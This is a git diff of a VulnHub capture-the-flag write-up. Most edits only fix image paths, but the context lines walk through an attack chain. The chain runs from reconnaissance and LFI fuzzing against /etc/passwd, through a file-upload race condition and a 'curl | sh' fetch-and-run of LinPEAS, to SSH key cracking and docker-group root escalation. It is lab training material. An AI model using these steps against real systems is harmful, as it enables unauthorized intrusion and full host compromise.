@@ -22,6 +22,8 @@ layout:
     visible: false
   actions:
     visible: true
+  anchors:
+    visible: true
 tags:
   - ctf-writeup
   - vulnhub
@@ -59,7 +61,7 @@ Skills:
 
 Set up the workspace by creating three folders to store important content, exploits, and Nmap reconnaissance results.
 
-<figure><img src="../../../.gitbook/assets/image (1971).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../../../../.gitbook/assets/image (1971).png" alt=""><figcaption></figcaption></figure>
 
 #### **IP address discovery with arp-scan:**
 
@@ -69,7 +71,7 @@ Using the arp-scan command to detect the machine's IP address:
 arp-scan -I ens33 --localnet --ignoredups
 ```
 
-<figure><img src="../../../.gitbook/assets/image (1976).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../../../../.gitbook/assets/image (1976).png" alt=""><figcaption></figcaption></figure>
 
 #### **Open Port Discovery with Nmap:**
 
@@ -79,7 +81,7 @@ Enumerate open ports and export the results to the "allPorts" file in the Nmap d
 nmap -p- --open -sS --min-rate 5000 -vvv -n -Pn 192.168.71.146 -oG allPorts
 ```
 
-<figure><img src="../../../.gitbook/assets/image (1972).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../../../../.gitbook/assets/image (1972).png" alt=""><figcaption></figcaption></figure>
 
 #### **Port Version Scan with Nmap :**
 
@@ -89,13 +91,13 @@ Use Nmap to scan service versions and save the output in the "targeted" file:
  nmap -sCV -p80 192.168.71.146 -oN targeted
 ```
 
-<figure><img src="../../../.gitbook/assets/image (1973).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../../../../.gitbook/assets/image (1973).png" alt=""><figcaption></figcaption></figure>
 
 #### Server scan with Wappalyzer:
 
 Using Wappalyzer to determine that the server is using Apache and PHP programming language.
 
-<figure><img src="../../../.gitbook/assets/image (1974).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../../../../.gitbook/assets/image (1974).png" alt=""><figcaption></figcaption></figure>
 
 #### **Identify the target version with WhatWeb**
 
@@ -105,7 +107,7 @@ Using WhatWeb to scan the website and identify the version of the machine (Ubunt
 whatweb http://192.168.71.146
 ```
 
-<figure><img src="../../../.gitbook/assets/image (1975).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../../../../.gitbook/assets/image (1975).png" alt=""><figcaption></figcaption></figure>
 
 ## Reconnaissance of `info.php`
 
@@ -117,27 +119,27 @@ Use **Gobuster** with a dictionary to find hidden access files.
 gobuster dir -u http://192.168.71.146/ -w /usr/share/SecLists/Discovery/Web-Content/directory-list-2.3-medium.txt -t 20 -x php,txt,html,php.bak
 ```
 
-<figure><img src="../../../.gitbook/assets/image (1977).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../../../../.gitbook/assets/image (1977).png" alt=""><figcaption></figcaption></figure>
 
 A file named **info.php** was located, which includes the entire PHP configuration of the server.
 
-<figure><img src="../../../.gitbook/assets/image (1979).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../../../../.gitbook/assets/image (1979).png" alt=""><figcaption></figcaption></figure>
 
 One can observe that there is no deactivated function.
 
-<figure><img src="../../../.gitbook/assets/image (1978).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../../../../.gitbook/assets/image (1978).png" alt=""><figcaption></figcaption></figure>
 
 ## Vulnerability File Upload:
 
 After locating the `info.php` file, explore the possibility of uploading files to the server.
 
-<figure><img src="../../../.gitbook/assets/image (1980).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../../../../.gitbook/assets/image (1980).png" alt=""><figcaption></figcaption></figure>
 
 **Intercept with Burp Suite:**
 
 Use Burp Suite to intercept the request. Change the method from "GET" to "POST".<br>
 
-<figure><img src="../../../.gitbook/assets/image (1981).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../../../../.gitbook/assets/image (1981).png" alt=""><figcaption></figcaption></figure>
 
 #### Request to import a text file to the server:
 
@@ -155,7 +157,7 @@ This is a Test
 ----pwned
 ```
 
-<figure><img src="../../../.gitbook/assets/image (1982).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../../../../.gitbook/assets/image (1982).png" alt=""><figcaption></figcaption></figure>
 
 **PHP Code Injection:**
 
@@ -177,7 +179,7 @@ Content-Type: text/plain
 
 Check if the injection was successful by confirming the presence of the "cmd.php" file on the server.
 
-<figure><img src="../../../.gitbook/assets/image (1983).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../../../../.gitbook/assets/image (1983).png" alt=""><figcaption></figcaption></figure>
 
 #### LFI search
 
@@ -187,15 +189,15 @@ To find a LFI vulnerability, we use the wfuz tool to identify a possible paramet
 wfuzz -c --hl=136 -t 200 -w /usr/share/SecLists/Discovery/Web-Content/directory-list-2.3-medium.txt -u "http://192.168.71.146/index.php?FUZZ=/etc/passwd"
 ```
 
-<figure><img src="../../../.gitbook/assets/image (1985).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../../../../.gitbook/assets/image (1985).png" alt=""><figcaption></figcaption></figure>
 
-<figure><img src="../../../.gitbook/assets/image (1984).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../../../../.gitbook/assets/image (1984).png" alt=""><figcaption></figcaption></figure>
 
 #### Difficulty with constant file change:
 
 Unfortunately, we cannot list the contents of the cmd.php file due to the constant change of the temporary folder:
 
-<figure><img src="../../../.gitbook/assets/image (1986).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../../../../.gitbook/assets/image (1986).png" alt=""><figcaption></figcaption></figure>
 
 ## Vulnerability Race Condition:
 
@@ -205,15 +207,15 @@ Use an [automated script](https://www.insomniasec.com/downloads/publications/php
 
 We adapt the script to our particular situation.
 
-<figure><img src="../../../.gitbook/assets/image (1987).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../../../../.gitbook/assets/image (1987).png" alt=""><figcaption></figcaption></figure>
 
-<figure><img src="../../../.gitbook/assets/image (1989).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../../../../.gitbook/assets/image (1989).png" alt=""><figcaption></figcaption></figure>
 
 #### Successful access to the machine:
 
 We manage to obtain access to the machine by exploiting the race condition.
 
-<figure><img src="../../../.gitbook/assets/image (1990).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../../../../.gitbook/assets/image (1990).png" alt=""><figcaption></figcaption></figure>
 
 #### Terminal Stabilization for Privilege Escalation:
 
@@ -232,15 +234,15 @@ stty rows 44 columns 184
 
 We observe that we are in a container and use the command to find the address of the actual container (192.168.150.1). Then we check if port 22 is open on this machine.
 
-<figure><img src="../../../.gitbook/assets/image (1991).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../../../../.gitbook/assets/image (1991).png" alt=""><figcaption></figcaption></figure>
 
-<figure><img src="../../../.gitbook/assets/image (1997).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../../../../.gitbook/assets/image (1997).png" alt=""><figcaption></figcaption></figure>
 
 ```bash
 echo '' > /dev/tcp/192.168.150.1/22
 ```
 
-<figure><img src="../../../.gitbook/assets/image (1998).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../../../../.gitbook/assets/image (1998).png" alt=""><figcaption></figcaption></figure>
 
 ### **System Enumeration (**[**LinPEAS**](https://github.com/carlospolop/PEASS-ng/tree/master/linPEAS)**):**
 
@@ -250,11 +252,11 @@ We use LinPEAS for the recognition of privileges:
 curl -L https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh | sh
 ```
 
-<figure><img src="../../../.gitbook/assets/image (1992).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../../../../.gitbook/assets/image (1992).png" alt=""><figcaption></figcaption></figure>
 
 #### We find an unexpected tgz folder in the root directory.
 
-<figure><img src="../../../.gitbook/assets/image (1993).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../../../../.gitbook/assets/image (1993).png" alt=""><figcaption></figcaption></figure>
 
 ```bash
 cp /.oldkeys.tgz /tmp/
@@ -269,13 +271,13 @@ tar -xf oldkeys.tgz
 
 We identify a pair of OpenSSH public and private SSH keys.
 
-<figure><img src="../../../.gitbook/assets/image (1994).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../../../../.gitbook/assets/image (1994).png" alt=""><figcaption></figcaption></figure>
 
 #### Private key cracking:
 
 * We observe that the private key is encrypted
 
-<figure><img src="../../../.gitbook/assets/image (1995).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../../../../.gitbook/assets/image (1995).png" alt=""><figcaption></figcaption></figure>
 
 * We use **ssh2john.py** to convert file content into a hash:
 
@@ -283,7 +285,7 @@ We identify a pair of OpenSSH public and private SSH keys.
 python2.7 /usr/share/john/ssh2john.py id_rsa
 ```
 
-<figure><img src="../../../.gitbook/assets/image (1996).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../../../../.gitbook/assets/image (1996).png" alt=""><figcaption></figcaption></figure>
 
 * Then we use John the Ripper to break the hash with a passwordlist.
 
@@ -291,29 +293,29 @@ python2.7 /usr/share/john/ssh2john.py id_rsa
 john -w:/usr/share/wordlists/rockyou.txt hash
 ```
 
-<figure><img src="../../../.gitbook/assets/image (1999).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../../../../.gitbook/assets/image (1999).png" alt=""><figcaption></figcaption></figure>
 
 #### Access as root:
 
 We get access to the machine as root.
 
-<figure><img src="../../../.gitbook/assets/image (2000).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../../../../.gitbook/assets/image (2000).png" alt=""><figcaption></figcaption></figure>
 
 ### **Abusing SSH Key Pair Trust to Escape the Container:**
 
 We try to migrate to another machine using the known/ hosts configuration in the container ssh directory, allowing us to connect to the admin user on the host machine.
 
-<figure><img src="../../../.gitbook/assets/image (2001).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../../../../.gitbook/assets/image (2001).png" alt=""><figcaption></figcaption></figure>
 
-<figure><img src="../../../.gitbook/assets/image (2002).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../../../../.gitbook/assets/image (2002).png" alt=""><figcaption></figcaption></figure>
 
 ### **Docker Group Abuse (Privilege Escalation):**
 
-#### [docker](../../../privesc/user-groups/docker-group-linux-privilege-escalation.md) Group Membership:
+#### [docker](../../../../../../privesc/user-groups/docker-group-linux-privilege-escalation.md) Group Membership:
 
 We observe that we are part of the docker group.
 
-<figure><img src="../../../.gitbook/assets/image (2004).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../../../../.gitbook/assets/image (2004).png" alt=""><figcaption></figcaption></figure>
 
 #### Using the docker group to overcome privileges:
 
@@ -323,8 +325,8 @@ We exploit our membership of the docker group to mount the privileges the real m
 docker run -dit -v /:/mnt/root --name privesc theart42/infovore
 ```
 
-<figure><img src="../../../.gitbook/assets/image (2005).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../../../../.gitbook/assets/image (2005).png" alt=""><figcaption></figcaption></figure>
 
 PWNED :)
 
-<figure><img src="../../../.gitbook/assets/image (2006).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../../../../.gitbook/assets/image (2006).png" alt=""><figcaption></figcaption></figure>
